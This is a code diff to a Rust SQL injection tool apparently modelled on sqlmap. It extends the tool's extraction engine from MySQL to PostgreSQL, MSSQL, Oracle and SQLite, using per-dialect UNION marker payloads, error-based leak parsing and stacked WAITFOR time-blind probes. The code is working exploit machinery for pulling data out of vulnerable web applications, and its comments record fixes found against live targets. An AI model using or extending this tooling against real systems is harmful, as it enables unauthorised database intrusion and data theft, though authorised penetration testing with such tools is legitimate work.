@@ -20,14 +20,15 @@ use crate::model::{InjectionPoint, Parameter};
 use anyhow::{anyhow, Result};
 use rsmap_http::{PageSignature, Response};
 use rsmap_payloads::{
-    default_boundaries, dialect::Dialect, generic::union_exprs, mysql, Boundary, Dbms, Technique,
+    default_boundaries, dialect::Dialect, generic::union_exprs, Boundary, Dbms, Technique,
 };
 
-/// Markers framing a UNION/error-surfaced value so it can be sliced out of the
-/// page. Hex forms are injected (quote-free); ASCII forms are searched for.
+/// Markers framing a UNION-surfaced value so it can be sliced out of the
+/// page. Quote-free literal forms are built per-dialect (see
+/// `Dialect::string_literal`), not hardcoded, since a bare `0x...` is MySQL/
+/// MSSQL-only syntax elsewhere.
 const MARK_PRE: &str = "qQrSmp";
 const MARK_POST: &str = "pMsRqQ";
-const MARK_PRE_HEX: &str = "0x715172536d70";
 
 /// Largest string length the blind engine will read (bounds request count).
 const MAX_BLIND_LEN: usize = 4096;
@@ -41,7 +42,8 @@ const MAX_CHAR_CODE: u32 = 255;
 pub enum Strategy {
     /// A `UNION ALL SELECT` with `cols` columns, value placed at `pos`.
     Union { cols: usize, pos: usize },
-    /// MySQL error-based (extractvalue/updatexml); may truncate long values.
+    /// Error-based: surface the value inside a DBMS error; may truncate long
+    /// values. Payloads are per-DBMS (see [`Dialect::error_payloads`]).
     ErrorBased,
     /// Boolean-blind, with page signatures of a known-true and known-false
     /// probe captured at establish time to classify later probes.
@@ -50,7 +52,11 @@ pub enum Strategy {
         false_sig: PageSignature,
     },
     /// Time-blind: a probe counts as "true" when it delays past `threshold_ms`.
-    Time { threshold_ms: u128 },
+    /// `stacked` is set on back-ends with no inline conditional-sleep
+    /// expression (MSSQL): the probe terminates the original statement and
+    /// appends a new one (`;IF (cond) WAITFOR DELAY ...`) via
+    /// [`Dialect::stacked_cond_sleep`] instead of an `AND`-appended condition.
+    Time { threshold_ms: u128, stacked: bool },
 }
 
 impl Strategy {
@@ -115,9 +121,17 @@ impl<'a> Retriever<'a> {
     // ---- UNION -----------------------------------------------------------
 
     async fn retrieve_union(&self, expr: &str, cols: usize, pos: usize) -> Result<Option<String>> {
-        // CONCAT(pre, value, post) so the slice is unambiguous even when the
-        // value is empty or embedded in surrounding markup.
-        let wrapped = format!("CONCAT({MARK_PRE_HEX},({expr}),{})", post_hex());
+        // Concat(pre, value, post) so the slice is unambiguous even when the
+        // value is empty or embedded in surrounding markup. Markers and the
+        // concat form must go through the dialect: a hardcoded MySQL-style
+        // `0x...` literal is misread as PostgreSQL 16+'s hex *integer*
+        // literal (not a byte string) — silently wrong, not an error — and a
+        // 3-argument `CONCAT` is invalid on Oracle (2-arg only). Found live
+        // against a real PostgreSQL 16 target.
+        let pre = self.dialect.string_literal(MARK_PRE);
+        let post = self.dialect.string_literal(MARK_POST);
+        let value_expr = format!("({expr})");
+        let wrapped = self.dialect.concat(&[&pre, &value_expr, &post]);
         let payload = union_exprs(cols, pos, &wrapped);
         let value = self.ctx.inject(&self.param, self.boundary, &payload);
         let resp = self.ctx.request(&self.param, &value).await?;
@@ -127,11 +141,11 @@ impl<'a> Retriever<'a> {
     // ---- error-based -----------------------------------------------------
 
     async fn retrieve_error(&self, expr: &str) -> Result<Option<String>> {
-        // sqlmap-style payloads already wrap the expression with 0x7e ('~').
-        for payload in mysql::error_payloads(expr) {
+        // Per-DBMS payloads wrap the expression with 0x7e ('~').
+        for payload in self.dialect.error_payloads(expr) {
             let value = self.ctx.inject(&self.param, self.boundary, &payload);
             let resp = self.ctx.request(&self.param, &value).await?;
-            if let Some(v) = slice_error_value(&resp.body) {
+            if let Some(v) = self.dialect.parse_error_value(&resp.body) {
                 return Ok(Some(v));
             }
         }
@@ -208,12 +222,36 @@ impl<'a> Retriever<'a> {
                 let resp = self.ctx.request(&self.param, &value).await?;
                 Ok(self.classify_true(&resp, true_sig, false_sig))
             }
-            Strategy::Time { threshold_ms } => {
-                let sleeper = self.dialect.cond_sleep(cond, self.ctx.time_sec.max(1));
-                let payload = format!(" AND {sleeper}");
+            Strategy::Time {
+                threshold_ms,
+                stacked,
+            } => {
+                let secs = self.ctx.time_sec.max(1);
+                let payload = if *stacked {
+                    let sleeper = self
+                        .dialect
+                        .stacked_cond_sleep(cond, secs)
+                        .expect("a stacked time strategy implies a stacked sleep template");
+                    format!(";{sleeper}")
+                } else {
+                    format!(" AND {}", self.dialect.cond_sleep(cond, secs))
+                };
                 let value = self.ctx.inject(&self.param, self.boundary, &payload);
+                // One retry: a target's own conditional-sleep implementation
+                // can occasionally under-deliver a multi-second delay by a
+                // wide margin (found live: SQL Server's `WAITFOR DELAY`
+                // itself — not this codebase, nor the pymssql/HTTP layer in
+                // front of it — undershot a 5s request by up to ~20% under
+                // container CPU scheduling, confirmed with Microsoft's own
+                // `sqlcmd`), which would otherwise misread a true condition
+                // as false and corrupt the extracted byte. Treat as true if
+                // *either* attempt crosses the threshold.
                 let resp = self.ctx.request(&self.param, &value).await?;
-                Ok(resp.elapsed.as_millis() >= *threshold_ms)
+                if resp.elapsed.as_millis() >= *threshold_ms {
+                    return Ok(true);
+                }
+                let resp2 = self.ctx.request(&self.param, &value).await?;
+                Ok(resp2.elapsed.as_millis() >= *threshold_ms)
             }
             _ => Err(anyhow!("eval_cond is only valid for blind strategies")),
         }
@@ -234,33 +272,12 @@ impl<'a> Retriever<'a> {
     }
 }
 
-/// POST marker hex, kept as a function to document its byte value (`pMsRqQ`).
-fn post_hex() -> String {
-    let hex: String = MARK_POST.bytes().map(|b| format!("{b:02x}")).collect();
-    format!("0x{hex}")
-}
-
 /// Extract text strictly between the first `pre` and the following `post`.
 fn slice_between(body: &str, pre: &str, post: &str) -> Option<String> {
     let start = body.find(pre)? + pre.len();
     let rest = &body[start..];
     let end = rest.find(post)?;
     Some(rest[..end].to_string())
-}
-
-/// Pull a value out of a MySQL error message that wrapped it with `~` (0x7e),
-/// e.g. `XPATH syntax error: '~shop'`.
-fn slice_error_value(body: &str) -> Option<String> {
-    let idx = body.find('~')?;
-    let rest = &body[idx + 1..];
-    // Stop at the first terminator the error adds after the value.
-    let end = rest.find(['\'', '~', '"', '\n']).unwrap_or(rest.len());
-    let v = rest[..end].trim();
-    if v.is_empty() {
-        None
-    } else {
-        Some(v.to_string())
-    }
 }
 
 /// Confirm a working extraction strategy against the target and build a
@@ -316,8 +333,10 @@ async fn try_point<'a>(
 ) -> Result<Option<Retriever<'a>>> {
     let wants = |t: Technique| ctx.techniques.contains(&t);
 
-    // DBMS for this point (forced, passive, or active MySQL probe);
-    // default to MySQL for the blind dialect when unknown.
+    // DBMS for this point (forced, passive, or active probe covering MySQL,
+    // PostgreSQL, MSSQL, Oracle, SQLite); default to MySQL's dialect only
+    // when none of those identify it (e.g. DB2/Firebird/Sybase, or an app
+    // that surfaces no distinguishing error text at all).
     let dbms = crate::fingerprint::detect_dbms(ctx, param, boundary, baseline)
         .await?
         .or(ctx.forced_dbms)
@@ -325,7 +344,7 @@ async fn try_point<'a>(
     let dialect = Dialect::for_dbms(dbms);
 
     if wants(Technique::Union) {
-        if let Some((cols, pos)) = find_union(ctx, param, boundary).await? {
+        if let Some((cols, pos)) = find_union(ctx, param, boundary, baseline).await? {
             return Ok(Some(Retriever {
                 ctx,
                 param: param.clone(),
@@ -354,10 +373,7 @@ async fn try_point<'a>(
         }
     }
 
-    if wants(Technique::Error)
-        && dbms == Dbms::MySql
-        && confirm_error(ctx, param, boundary, baseline).await?
-    {
+    if wants(Technique::Error) && confirm_error(ctx, param, boundary, baseline, &dialect).await? {
         return Ok(Some(Retriever {
             ctx,
             param: param.clone(),
@@ -369,12 +385,17 @@ async fn try_point<'a>(
     }
 
     if wants(Technique::TimeBlind) {
-        if let Some(threshold_ms) = confirm_time(ctx, param, boundary, baseline).await? {
+        if let Some((threshold_ms, stacked)) =
+            confirm_time(ctx, param, boundary, baseline, &dialect).await?
+        {
             return Ok(Some(Retriever {
                 ctx,
                 param: param.clone(),
                 boundary,
-                strategy: Strategy::Time { threshold_ms },
+                strategy: Strategy::Time {
+                    threshold_ms,
+                    stacked,
+                },
                 dialect,
                 dbms,
             }));
@@ -389,6 +410,7 @@ async fn find_union(
     ctx: &DetectCtx,
     param: &Parameter,
     boundary: &Boundary,
+    baseline: &Baseline,
 ) -> Result<Option<(usize, usize)>> {
     use rand::Rng;
     for cols in 1..=ctx.union_cols_max {
@@ -398,7 +420,11 @@ async fn find_union(
             let payload = rsmap_payloads::generic::union_nulls(cols, Some(pos), &mk);
             let value = ctx.inject(param, boundary, &payload);
             let resp = ctx.request(param, &value).await?;
-            if resp.body.contains(&mk) {
+            // Must look like a real result, not the marker merely echoed
+            // inside a DB error (see `marker_reflected`'s doc comment) —
+            // found live: a wrong column position otherwise locks in and
+            // every later retrieval through it silently returns nothing.
+            if crate::techniques::marker_reflected(&resp, &mk, baseline) {
                 return Ok(Some((cols, pos)));
             }
         }
@@ -433,13 +459,26 @@ async fn confirm_error(
     param: &Parameter,
     boundary: &Boundary,
     baseline: &Baseline,
+    dialect: &Dialect,
 ) -> Result<bool> {
-    let baseline_err = rsmap_payloads::errors::match_error(&baseline.response.body);
-    for payload in mysql::error_payloads(mysql::version_expr()) {
+    // Require the probe to actually leak a value through
+    // `dialect.parse_error_value` — the exact mechanism `retrieve_error`
+    // uses — not merely that some known DBMS error signature appears.
+    // Found live: a wrong boundary (e.g. a single-quote boundary against an
+    // unquoted-numeric context) throws an unrelated syntax error that still
+    // matches a known signature, "confirming" error-based at a boundary
+    // where it can't actually extract anything — every later retrieval
+    // through it then returns garbage or nothing.
+    let payloads = dialect.error_payloads(&dialect.banner());
+    if payloads.is_empty() {
+        return Ok(false);
+    }
+    let baseline_leak = dialect.parse_error_value(&baseline.response.body);
+    for payload in payloads {
         let value = ctx.inject(param, boundary, &payload);
         let resp = ctx.request(param, &value).await?;
-        if let Some(found) = rsmap_payloads::errors::match_error(&resp.body) {
-            if baseline_err != Some(found) {
+        if let Some(leaked) = dialect.parse_error_value(&resp.body) {
+            if Some(leaked) != baseline_leak {
                 return Ok(true);
             }
         }
@@ -448,20 +487,29 @@ async fn confirm_error(
 }
 
 /// Confirm time-blind at this point; return the delay threshold in ms.
+/// Confirm time-blind at this point; return `(threshold_ms, stacked)` on
+/// success. `stacked` tells the retriever to frame later probes as a stacked
+/// statement (see [`Strategy::Time`]) rather than an `AND`-appended condition.
 async fn confirm_time(
     ctx: &DetectCtx,
     param: &Parameter,
     boundary: &Boundary,
     baseline: &Baseline,
-) -> Result<Option<u128>> {
+    dialect: &Dialect,
+) -> Result<Option<(u128, bool)>> {
     let secs = ctx.time_sec.max(1);
     let threshold_ms = (secs as u128) * 1000 * 9 / 10; // 0.9 * delay
     if baseline.response.elapsed.as_millis() >= threshold_ms {
         return Ok(None);
     }
-    // A conditional sleep that is always true.
-    let sleeper = Dialect::for_dbms(Dbms::MySql).cond_sleep("1=1", secs);
-    let payload = format!(" AND {sleeper}");
+
+    // Back-ends with no inline conditional sleep (MSSQL) use a stacked
+    // WAITFOR statement instead of an AND-appended condition.
+    let (payload, stacked) = match dialect.stacked_cond_sleep("1=1", secs) {
+        Some(sleeper) => (format!(";{sleeper}"), true),
+        None => (format!(" AND {}", dialect.cond_sleep("1=1", secs)), false),
+    };
+
     let value = ctx.inject(param, boundary, &payload);
     let r1 = ctx.request(param, &value).await?;
     if r1.elapsed.as_millis() < threshold_ms {
@@ -471,7 +519,7 @@ async fn confirm_time(
     if r2.elapsed.as_millis() < threshold_ms {
         return Ok(None);
     }
-    Ok(Some(threshold_ms))
+    Ok(Some((threshold_ms, stacked)))
 }
 
 #[cfg(test)]
@@ -486,23 +534,5 @@ mod tests {
             Some("shop".into())
         );
         assert_eq!(slice_between("no markers", MARK_PRE, MARK_POST), None);
-    }
-
-    #[test]
-    fn slice_error_value_reads_after_tilde() {
-        let body = "XPATH syntax error: '~8.0.35'";
-        assert_eq!(slice_error_value(body), Some("8.0.35".into()));
-    }
-
-    #[test]
-    fn post_hex_is_marker_bytes() {
-        // 'pMsRqQ' => 70 4d 73 52 71 51
-        assert_eq!(post_hex(), "0x704d73527151");
-    }
-
-    #[test]
-    fn pre_hex_matches_marker() {
-        let hex: String = MARK_PRE.bytes().map(|b| format!("{b:02x}")).collect();
-        assert_eq!(format!("0x{hex}"), MARK_PRE_HEX);
     }
 }
